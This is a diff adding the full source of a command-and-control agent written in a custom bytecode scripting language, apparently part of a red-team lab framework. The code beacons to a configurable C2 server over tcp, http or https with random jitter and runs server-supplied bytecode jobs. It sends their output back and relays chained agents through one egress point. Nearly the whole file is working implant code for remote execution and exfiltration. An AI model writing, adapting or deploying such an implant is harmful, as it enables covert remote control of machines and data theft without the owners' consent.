@@ -1,0 +1,588 @@
+# Cube agent (.cube)
+#
+# Long-running bytecode host executed by `cuber`. It connects to the management
+# server, polls for bytecode jobs, imports each job as procedure 250 and runs
+# it, forwarding job output back to the operator.
+#
+# Quirk to remember when editing this file: mbc1 has ONE shared variable
+# namespace (no per-function locals). Every local name below is unique across
+# the whole file, or it would silently alias another function's variable.
+#
+# Wire protocol (server <-> agent), shared by both transports:
+#   Agent sends:  "HELLO <platform>\n" once after connect
+#                 "ID <agent-id>\n" right after HELLO (stable beacon identity)
+#   Agent polls:  "POLL\n"
+#   Server replies with either:
+#     - "NOOP\n" (nothing to do)
+#     - optional "JOB <arghex> <arghex> ...\n" followed by a line of bytecode hex
+#   Agent executes the job (PROC_IMPORT proc id 250), sends "DONE\n",
+#   then unloads the job procedures with PROC_CLEAR.
+#   Job prints are forwarded to the server via the PROC 2 print hook:
+#     - "OUT <hex(utf8(line))>\n"
+#
+# Transports (read from the config store, so they can be reconfigured at
+# runtime with the console `c2` command - see docs/management_server.md):
+#   C2.TRAN : "tcp" (persistent connection), "http" (per-beacon POST) or
+#             "https" (same beacon protocol over TLS, via HTTP_REQUEST)
+#   C2.HOST : server host          C2.PORT : server port (string)
+#   C2.POLL : base beacon/poll interval in ms
+#   C2.JITR : extra random jitter (ms) added to every interval
+# In beacon mode (http/https) output is buffered in an outbox and uploaded
+# with the next beacon POST body (a job's prints travel with the DONE marker).
+# NOTE: "https" needs a build with curl (BCVM_ENABLE_CURL); "http" is
+# hand-built on plain NET_* sockets and works in every build.
+#
+# Link mode (agent chaining): when C2.LNKP holds a port, this agent also
+# RELAYS other agents through its own C2 connection (single egress point).
+# Chained agents point their C2.HOST/PORT at this agent's LNKH:LNKP and use
+# the plain tcp transport - no chaining-specific logic on their side:
+#   child --> relay : normal protocol lines (HELLO/ID/OUT/DONE/POLL)
+#   relay --> C2    : each child line prefixed with "L <tag> "
+#   C2     --> relay: replies prefixed with "L <tag> ", routed to the child
+# The relay handles up to 6 chained agents and works over tcp/http/https.
+#
+# Procedure-ID (proc id) layout (see docs/agent.md):
+#   2        print hook (this module)
+#   101      one cycle over the current transport
+#   102      beacon exchange (HTTP)
+#   250      imported job entry
+#   300+     this module's auto-assigned functions
+#   3000+    job modules' functions (cleared after each job)
+
+# Make hostcall failures non-fatal (the agent must keep running).
+# Capabilities (network/process/FFI/FS) are ON by default in the engine and
+# the step budget is unlimited - see docs/security_policy.md.
+config.set("VMRT", "NOFL", 1)
+
+# C2 profile defaults (operator may override at runtime via `c2` jobs).
+config.set("C2", "HOST", "127.0.0.1")
+config.set("C2", "PORT", "9001")  # string port expected by NET_CONNECT
+config.set("C2", "TRAN", "tcp")
+config.set("C2", "POLL", 200)     # ms
+config.set("C2", "JITR", 0)       # ms of extra random jitter
+config.set("C2", "LNKP", "")      # link listen port ("" = chaining off)
+config.set("C2", "LNKH", "127.0.0.1")  # link listen host
+# Launch override - trailing command-line arguments retarget the C2 without
+# recompiling:   ./cuber agent.bc [host] [port]
+#   ./cuber agents/cube_agent.bc 10.0.0.5 9002
+if args.count() >= 2:
+    config.set("C2", "HOST", args.get(0))
+    config.set("C2", "PORT", args.get(1))
+
+sock = -1          # TCP socket handle (-1 = disconnected)
+hello_sent = 0     # HELLO sent on the current connection
+rx_buf = ""        # accumulator for received lines
+outbox = ""        # lines waiting for the next HTTP beacon
+last_tran = ""     # last applied profile (change forces reconnect)
+last_host = ""
+last_port = ""
+agent_id = ""      # stable beacon identity
+lk_ls = -1         # link listener handle (-1 = none)
+lk_n = 0           # link tag counter
+lk_ret = ""        # out-record of _lk_one (updated per child cycle)
+lk_s0 = -1         # chained-child sockets (-1 = free slot)
+lk_r0 = ""         # ...and their records "tag\x01rx-buffer"
+lk_s1 = -1
+lk_r1 = ""
+lk_s2 = -1
+lk_r2 = ""
+lk_s3 = -1
+lk_r3 = ""
+lk_s4 = -1
+lk_r4 = ""
+lk_s5 = -1
+lk_r5 = ""
+
+
+def _str_slice(si_s, si_start, si_end):
+    # Slice a string by byte offsets [start, end)
+    si_b = host("STR_TO_UTF8_BYTES", si_s)
+    si_bb = bytes.slice(si_b, si_start, si_end - si_start)
+    return host("BYTES_UTF8_TO_STR", si_bb)
+
+
+# PROC 2: print hook. Receives one argument: the rendered line.
+def _httplike(hl_t):
+    # true for beacon transports (http/https): output goes to the outbox
+    if hl_t == "http":
+        return 1
+    if hl_t == "https":
+        return 1
+    return 0
+
+
+def proc_2(hook_line):
+    hook_framed = "OUT " + bytes.to_hex(host("STR_TO_UTF8_BYTES", hook_line)) + "\n"
+    if _httplike(last_tran) == 1:
+        # Beacon mode: buffer the line, uploaded with the next beacon.
+        # Beyond 1 MiB the line is dropped: the agent must stay small even
+        # if the server is unreachable for a very long time.
+        if host("STRLEN", outbox) < 1048576:
+            outbox = outbox + hook_framed
+        return 0
+    if sock < 0:
+        return 0
+    host("NET_SEND_TRY", sock, hook_framed)
+    return 0
+
+
+def _send_framed(sf_text):
+    # Send a protocol line on the current connection; in beacon mode buffer it.
+    if _httplike(last_tran) == 1:
+        if host("STRLEN", outbox) < 1048576:
+            outbox = outbox + sf_text
+        return 0
+    if sock < 0:
+        return 0
+    host("NET_SEND_TRY", sock, sf_text)
+    return 0
+
+
+def _reset_conn():
+    # Close the socket BEFORE dropping the handle: the engine socket table
+    # is fixed (64 slots) - a handle dropped without NET_CLOSE leaks a
+    # slot AND a file descriptor, and the agent would permanently lose
+    # connectivity after 64 reconnects.
+    if sock >= 0:
+        host("NET_CLOSE", sock)
+    sock = -1
+    hello_sent = 0
+    return 0
+
+
+def _send_hello_if_needed():
+    # HELLO rides once per connection; the ID line is added by _beacon_*
+    # on every beacon (beacons are stateless POSTs).
+    if hello_sent != 0:
+        return 0
+    sh_plat = host("SYS_PLATFORM")
+    hello_sent = 1
+    _send_framed("HELLO " + sh_plat + "\n")
+    if _httplike(last_tran) == 1:
+        return 0
+    return _send_framed("ID " + agent_id + "\n")
+
+
+def _set_args_from_job_line(aj_line):
+    # line: "JOB <hex> <hex> ...\n"
+    aj_parts = host("STR_BETWEEN", aj_line, "JOB ", "\n")
+    if aj_parts == "":
+        host("ARGS_SET_HEX", 0, "")
+        return 0
+    # argc = number of space-separated hex tokens
+    aj_argc = 1
+    aj_i = 0
+    aj_j = host("STR_FIND", aj_parts, " ", aj_i)
+    while aj_j >= 0:
+        aj_argc = aj_argc + 1
+        aj_i = aj_j + 1
+        aj_j = host("STR_FIND", aj_parts, " ", aj_i)
+    host("ARGS_SET_HEX", aj_argc, aj_parts)
+    return 0
+
+
+def _run_job(rj_blob):
+    # Import the module as proc 250 and run it. `calltry` never raises on a
+    # nonzero status, so DONE is always sent even for failing jobs.
+    # A fresh MEM scope per job: MEM_SCOPE_POP frees every memory handle the
+    # job allocated (64 blocks x 64 KiB would otherwise leak per job and
+    # kill a long-running beacon in hours).
+    rj_freed = host("MEM_SCOPE_PUSH")
+    rj_err = host("PROC_IMPORT", 250, 0, rj_blob)
+    if rj_err == 0:
+        calltry(250)
+        # Unload the job's procedures (jobs use proc ids 3000-64999).
+        host("PROC_CLEAR", 3000, 64999)
+    # Report job failures to the operator (geterr is scoped to the job:
+    # PROC_IMPORT resets last_error, so the code below is the job's own
+    # verdict, not a stale one from a previous cycle).
+    rj_jerr = geterr()
+    if rj_jerr != 0:
+        proc_2("[agent] job failed: code " + str(rj_jerr) + " (" + sys.errstr(rj_jerr) + ")")
+    # Clear args after each job to avoid leaking them across runs.
+    host("ARGS_SET_HEX", 0, "")
+    # Release all mem handles the job allocated in this scope.
+    rj_freed = host("MEM_SCOPE_POP")
+    # Report completion whatever happened inside the job.
+    _send_framed("DONE\n")
+    return 0
+
+
+def _process_lines():
+    # Consume complete lines from rx_buf and act on them.
+    pl_nl = host("STR_FIND", rx_buf, "\n", 0)
+    if pl_nl < 0:
+        if host("STRLEN", rx_buf) > 262144:
+            # 256 KiB without a newline: protocol violation (or a hostile
+            # peer) - drop the buffer rather than growing forever.
+            rx_buf = ""
+        return 0
+    while pl_nl >= 0:
+        # include the newline in the consumed line
+        pl_line = _str_slice(rx_buf, 0, pl_nl + 1)
+        pl_sl = host("STRLEN", rx_buf)
+        rx_buf = _str_slice(rx_buf, pl_nl + 1, pl_sl)
+
+        if host("STR_STARTSWITH", pl_line, "L ") != 0:
+            # chained-agent reply from the C2: route to the tagged child
+            _lk_route(pl_line)
+        else:
+            if pl_line != "NOOP\n":
+                if host("STR_STARTSWITH", pl_line, "JOB ") != 0:
+                    _set_args_from_job_line(pl_line)
+                else:
+                    # Otherwise treat the line as job bytecode hex.
+                    pl_hx = host("STR_BETWEEN", pl_line, "", "\n")
+                    if pl_hx != "":
+                        pl_blob = bytes.from_hex(pl_hx)
+                        _run_job(pl_blob)
+
+        pl_nl = host("STR_FIND", rx_buf, "\n", 0)
+    return 0
+
+
+def _cycle_tcp(tc_h, tc_p):
+    if sock < 0:
+        sock = host("NET_CONNECT_TRY", tc_h, tc_p)
+        if sock < 0:
+            return 0
+        hello_sent = 0
+
+    _send_hello_if_needed()
+
+    # Drain any output stranded in the outbox by a transport switch
+    # (e.g. the ack and DONE of the job that switched us back to TCP).
+    if outbox != "":
+        host("NET_SEND_TRY", sock, outbox)
+        outbox = ""
+
+    tc_sent = host("NET_SEND_TRY", sock, "POLL\n")
+    if tc_sent < 0:
+        _reset_conn()
+        return 0
+
+    # Bounded wait: the engine recv is BLOCKING, so a hung server or a
+    # blackholed path must be caught here (the timeout lives in the agent,
+    # not in the engine). No reply within 5 s = dead path -> reconnect.
+    if host("NET_POLL", sock, 5000) == 0:
+        _reset_conn()
+        return 0
+
+    # Drain everything readable now; readable + empty read = EOF. Bounded
+    # to 64 chunks per cycle so a flooding peer cannot starve the loop,
+    # leftover data is picked up by the next cycle.
+    tc_guard = 0
+    tc_stop = 0
+    tc_eof = 0
+    while tc_stop == 0:
+        if host("NET_POLL", sock, 0) == 0:
+            tc_stop = 1
+        else:
+            tc_chunk = host("NET_RECV_TRY", sock, 65536)
+            if tc_chunk == "":
+                tc_stop = 1
+                tc_eof = 1
+            else:
+                rx_buf = rx_buf + tc_chunk
+                tc_guard = tc_guard + 1
+                if tc_guard >= 64:
+                    tc_stop = 1
+    _process_lines()
+    if tc_eof == 1:
+        _reset_conn()
+    return 0
+
+
+def _beacon_http(bb_h, bb_p):
+    # One HTTP beacon: upload pending output (one POST /beacon), poll for
+    # jobs, execute them, buffer their output for the next beacon.
+    # The ID line rides in EVERY beacon: beacons are stateless POSTs, the
+    # server identifies the session by beacon id, not by connection.
+    bb_body = "ID " + agent_id + "\n" + outbox + "POLL\n"
+    outbox = ""
+
+    bb_req = "POST /beacon HTTP/1.1\r\n"
+    bb_req = bb_req + "Host: " + bb_h + ":" + bb_p + "\r\n"
+    bb_req = bb_req + "Content-Type: text/plain\r\n"
+    bb_req = bb_req + "Content-Length: " + str(host("STRLEN", bb_body)) + "\r\n"
+    bb_req = bb_req + "Connection: close\r\n\r\n"
+    bb_req = bb_req + bb_body
+
+    bb_s = host("NET_CONNECT_TRY", bb_h, bb_p)
+    if bb_s < 0:
+        return 0
+    if host("NET_SEND_TRY", bb_s, bb_req) < 0:
+        host("NET_CLOSE", bb_s)
+        return 0
+
+    # Read the whole response; the server closes the connection after it.
+    # Every read is gated by a poll with timeout: a stalled server must
+    # not hang the agent (the engine recv is blocking). Response capped at
+    # 16 MiB (256 x 64 KiB) as a hard bound.
+    bb_resp = ""
+    bb_guard = 0
+    bb_stop = 0
+    while bb_stop == 0:
+        if host("NET_POLL", bb_s, 5000) == 0:
+            bb_stop = 1
+        else:
+            bb_chunk = host("NET_RECV_TRY", bb_s, 65536)
+            if bb_chunk == "":
+                bb_stop = 1
+            else:
+                bb_resp = bb_resp + bb_chunk
+                bb_guard = bb_guard + 1
+                if bb_guard >= 256:
+                    bb_stop = 1
+    host("NET_CLOSE", bb_s)
+
+    # Strip HTTP headers: everything before the first \r\n\r\n.
+    bb_sep = host("STR_FIND", bb_resp, "\r\n\r\n", 0)
+    if bb_sep < 0:
+        return 0
+    bb_rl = host("STRLEN", bb_resp)
+    bb_body2 = _str_slice(bb_resp, bb_sep + 4, bb_rl)
+
+    rx_buf = rx_buf + bb_body2
+    _process_lines()
+    return 0
+
+
+def _lk_rtag(lr_rec):
+    # record = "tag\x01rx-buffer" -> the tag field
+    lr_i = host("STR_FIND", lr_rec, "\x01", 0)
+    if lr_i < 0:
+        return lr_rec
+    return _str_slice(lr_rec, 0, lr_i)
+
+
+def _lk_rrem(lr_rec):
+    # record = "tag\x01rx-buffer" -> the rx-buffer field
+    lr_i = host("STR_FIND", lr_rec, "\x01", 0)
+    if lr_i < 0:
+        return ""
+    lr_len = host("STRLEN", lr_rec)
+    return _str_slice(lr_rec, lr_i + 1, lr_len)
+
+
+def _lk_rmk(rm_tag, rm_rem):
+    return rm_tag + "\x01" + rm_rem
+
+
+def _lk_one(lo_sock, lo_rec):
+    # Drain one chained child: complete lines are forwarded to the C2 with
+    # the child's tag. Returns the socket (-1 = child gone) and leaves the
+    # updated record in lk_ret.
+    lk_ret = lo_rec
+    if lo_rec == "":
+        return -1
+    if lo_sock < 0:
+        return -1
+    if host("NET_POLL", lo_sock, 0) == 0:
+        return lo_sock
+    lo_chunk = host("NET_RECV_TRY", lo_sock, 65536)
+    if lo_chunk == "":
+        host("NET_CLOSE", lo_sock)
+        lk_ret = ""
+        return -1
+    lo_rem = _lk_rrem(lo_rec) + lo_chunk
+    lo_nl = host("STR_FIND", lo_rem, "\n", 0)
+    while lo_nl >= 0:
+        lo_line = _str_slice(lo_rem, 0, lo_nl + 1)
+        _send_framed("L " + _lk_rtag(lo_rec) + " " + lo_line)
+        lo_rem = _str_slice(lo_rem, lo_nl + 1, host("STRLEN", lo_rem))
+        lo_nl = host("STR_FIND", lo_rem, "\n", 0)
+    if host("STRLEN", lo_rem) > 2097152:
+        # 2 MiB without a newline: the child violates the line protocol -
+        # drop it instead of growing the relay record forever.
+        host("NET_CLOSE", lo_sock)
+        lk_ret = ""
+        return -1
+    lk_ret = _lk_rmk(_lk_rtag(lo_rec), lo_rem)
+    return lo_sock
+
+
+def _lk_accept():
+    # Non-blocking accept (NET_LISTEN listeners never block): put the new
+    # child into the first free slot, tag it, or drop it when full.
+    la_c = host("NET_ACCEPT", lk_ls)
+    if la_c < 0:
+        return 0
+    lk_n = lk_n + 1
+    la_tag = agent_id + "." + str(lk_n)
+    la_rec = _lk_rmk(la_tag, "")
+    if lk_r0 == "":
+        lk_s0 = la_c
+        lk_r0 = la_rec
+        return 0
+    if lk_r1 == "":
+        lk_s1 = la_c
+        lk_r1 = la_rec
+        return 0
+    if lk_r2 == "":
+        lk_s2 = la_c
+        lk_r2 = la_rec
+        return 0
+    if lk_r3 == "":
+        lk_s3 = la_c
+        lk_r3 = la_rec
+        return 0
+    if lk_r4 == "":
+        lk_s4 = la_c
+        lk_r4 = la_rec
+        return 0
+    if lk_r5 == "":
+        lk_s5 = la_c
+        lk_r5 = la_rec
+        return 0
+    host("NET_CLOSE", la_c)  # all 6 slots busy
+    return 0
+
+
+def _lk_route(rt_line):
+    # "L <tag> <rest>\n" from the C2 -> forward <rest> to the tagged child.
+    rt_rest = host("STR_BETWEEN", rt_line, "L ", "\n")
+    rt_sp = host("STR_FIND", rt_rest, " ", 0)
+    if rt_sp < 0:
+        return 0
+    rt_tag = _str_slice(rt_rest, 0, rt_sp)
+    rt_msg = _str_slice(rt_rest, rt_sp + 1, host("STRLEN", rt_rest)) + "\n"
+    if lk_r0 != "":
+        if _lk_rtag(lk_r0) == rt_tag:
+            host("NET_SEND_TRY", lk_s0, rt_msg)
+            return 0
+    if lk_r1 != "":
+        if _lk_rtag(lk_r1) == rt_tag:
+            host("NET_SEND_TRY", lk_s1, rt_msg)
+            return 0
+    if lk_r2 != "":
+        if _lk_rtag(lk_r2) == rt_tag:
+            host("NET_SEND_TRY", lk_s2, rt_msg)
+            return 0
+    if lk_r3 != "":
+        if _lk_rtag(lk_r3) == rt_tag:
+            host("NET_SEND_TRY", lk_s3, rt_msg)
+            return 0
+    if lk_r4 != "":
+        if _lk_rtag(lk_r4) == rt_tag:
+            host("NET_SEND_TRY", lk_s4, rt_msg)
+            return 0
+    if lk_r5 != "":
+        if _lk_rtag(lk_r5) == rt_tag:
+            host("NET_SEND_TRY", lk_s5, rt_msg)
+            return 0
+    return 0
+
+
+def _lk_cycle():
+    # One link pass: (re)open the listener, accept pending children, drain
+    # them. Forwarded lines ride the current transport (outbox in beacon
+    # mode, the socket in tcp mode) because they go through _send_framed.
+    lc_p = config.get("C2", "LNKP")
+    if lc_p == "":
+        if lk_ls >= 0:
+            host("NET_CLOSE", lk_ls)
+            lk_ls = -1
+        return 0
+    if lk_ls < 0:
+        lk_ls = host("NET_LISTEN", config.get("C2", "LNKH"), lc_p)
+        if lk_ls < 0:
+            return 0
+    _lk_accept()
+    lk_s0 = _lk_one(lk_s0, lk_r0)
+    if lk_s0 < 0:
+        lk_r0 = ""
+    else:
+        lk_r0 = lk_ret
+    lk_s1 = _lk_one(lk_s1, lk_r1)
+    if lk_s1 < 0:
+        lk_r1 = ""
+    else:
+        lk_r1 = lk_ret
+    lk_s2 = _lk_one(lk_s2, lk_r2)
+    if lk_s2 < 0:
+        lk_r2 = ""
+    else:
+        lk_r2 = lk_ret
+    lk_s3 = _lk_one(lk_s3, lk_r3)
+    if lk_s3 < 0:
+        lk_r3 = ""
+    else:
+        lk_r3 = lk_ret
+    lk_s4 = _lk_one(lk_s4, lk_r4)
+    if lk_s4 < 0:
+        lk_r4 = ""
+    else:
+        lk_r4 = lk_ret
+    lk_s5 = _lk_one(lk_s5, lk_r5)
+    if lk_s5 < 0:
+        lk_r5 = ""
+    else:
+        lk_r5 = lk_ret
+    return 0
+
+
+def _beacon_https(bs_h, bs_p):
+    # One HTTPS beacon: same protocol as _beacon_http but the POST goes
+    # through the VM's HTTP_REQUEST hostcall (libcurl), so the exchange is
+    # TLS-encrypted. Needs a curl-enabled build; with the lab policy
+    # (insecure TLS on) the server certificate is not verified.
+    # outbox is NOT cleared before the request: if the beacon fails, the
+    # pending output stays buffered and rides with the next successful one.
+    bs_body = "ID " + agent_id + "\n" + outbox + "POLL\n"
+
+    bs_url = "https://" + bs_h + ":" + bs_p + "/beacon"
+    bs_resp = http.request_body("POST", bs_url, bs_body, "Content-Type: text/plain\n")
+    if bytes.len(bs_resp) == 0:
+        # The beacon failed (no curl / network / TLS refusal).
+        return 0
+    outbox = ""
+    rx_buf = rx_buf + enc.utf8_to_str(bs_resp)
+    _process_lines()
+    return 0
+
+
+def proc_101():
+    # Apply the C2 profile each cycle so `c2` changes take effect at once.
+    cfg_h = config.get("C2", "HOST")
+    cfg_p = config.get("C2", "PORT")
+    cfg_t = config.get("C2", "TRAN")
+    if cfg_h != last_host:
+        _reset_conn()
+    else:
+        if cfg_p != last_port:
+            _reset_conn()
+        else:
+            if cfg_t != last_tran:
+                _reset_conn()
+    last_host = cfg_h
+    last_port = cfg_p
+    last_tran = cfg_t
+
+    # Chained agents first: their lines ride the exchange below.
+    _lk_cycle()
+
+    # HELLO/ID ride along in every beacon too.
+    _send_hello_if_needed()
+
+    if cfg_t == "http":
+        _beacon_http(cfg_h, cfg_p)
+    else:
+        if cfg_t == "https":
+            _beacon_https(cfg_h, cfg_p)
+        else:
+            _cycle_tcp(cfg_h, cfg_p)
+    return 0
+
+
+# Stable per-process identity (ties HTTP beacons to one server-side agent).
+agent_id = str(sys.rand_int(100000, 999999)) + "-" + host("SYS_PLATFORM")
+
+while True:
+    calltry(101)
+    ml_poll = config.get("C2", "POLL")
+    ml_jitr = config.get("C2", "JITR")
+    ml_delay = ml_poll + sys.rand_int(0, ml_jitr)
+    if ml_delay < 0:
+        ml_delay = ml_poll
+    host("SLEEP_MS", ml_delay)
